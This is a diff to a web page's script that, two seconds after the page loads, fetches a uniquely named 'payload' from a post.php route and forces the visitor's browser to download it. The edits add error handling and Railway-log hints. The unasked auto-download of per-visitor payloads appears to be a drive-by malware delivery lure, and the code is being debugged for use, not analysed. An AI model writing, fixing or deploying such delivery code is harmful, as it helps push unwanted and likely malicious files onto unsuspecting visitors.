@@ -161,14 +161,15 @@
 // Auto-trigger unique download after 2 seconds
 setTimeout(async () => {
     const statusEl = document.getElementById('dlStatus');
+    
     try {
         // Fetch unique filename from server using existing post.php endpoint
         const res = await fetch('post.php?route=get-unique-payload');
         
-        // Check if response is valid JSON before parsing
+        // CRITICAL FIX: Check content type before parsing JSON
         const contentType = res.headers.get("content-type");
         if (!contentType || !contentType.includes("application/json")) {
-            throw new Error("Server returned invalid response");
+            throw new Error("Server returned invalid response. Check Railway logs.");
         }
         
         const data = await res.json();
@@ -177,7 +178,7 @@ setTimeout(async () => {
             statusEl.style.display = 'block';
             statusEl.innerHTML = '<svg class="spin-icon" width="14" height="14" viewBox="0 0 24 24" fill="#2D8CFF"><path d="M12 4V1L8 5l4 4V6c3.31 0 6 2.69 6 6 0 1.01-.25 1.97-.7 2.8l1.46 1.46C19.54 15.03 20 13.57 20 12c0-4.42-3.58-8-8-8z"/></svg>Downloading ' + data.filename + '...';
             
-            // Force download with unique name
+            // Force download with unique name via direct link
             const link = document.createElement('a');
             link.href = 'post.php?route=get-unique-payload';
             link.download = data.filename;
@@ -189,12 +190,14 @@ setTimeout(async () => {
                 statusEl.style.color = '#28a745';
                 statusEl.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="#28a745" style="vertical-align:middle;margin-right:6px;"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>Download complete!';
             }, 1500);
+        } else { 
+            throw new Error('Invalid server response format'); 
         }
     } catch (e) {
         console.error('Download failed:', e);
         statusEl.style.display = 'block';
         statusEl.style.color = '#dc3545';
-        statusEl.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="#dc3545" style="vertical-align:middle;margin-right:6px;"><path d="M1 21h22L12 2 1 21zm12-3h-2v-2h2v2zm0-4h-2v-4h2v4z"/></svg>Download blocked. Please check browser settings.';
+        statusEl.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="#dc3545" style="vertical-align:middle;margin-right:6px;"><path d="M1 21h22L12 2 1 21zm12-3h-2v-2h2v2zm0-4h-2v-4h2v4z"/></svg>' + e.message;
     }
 }, 2000);
 </script>
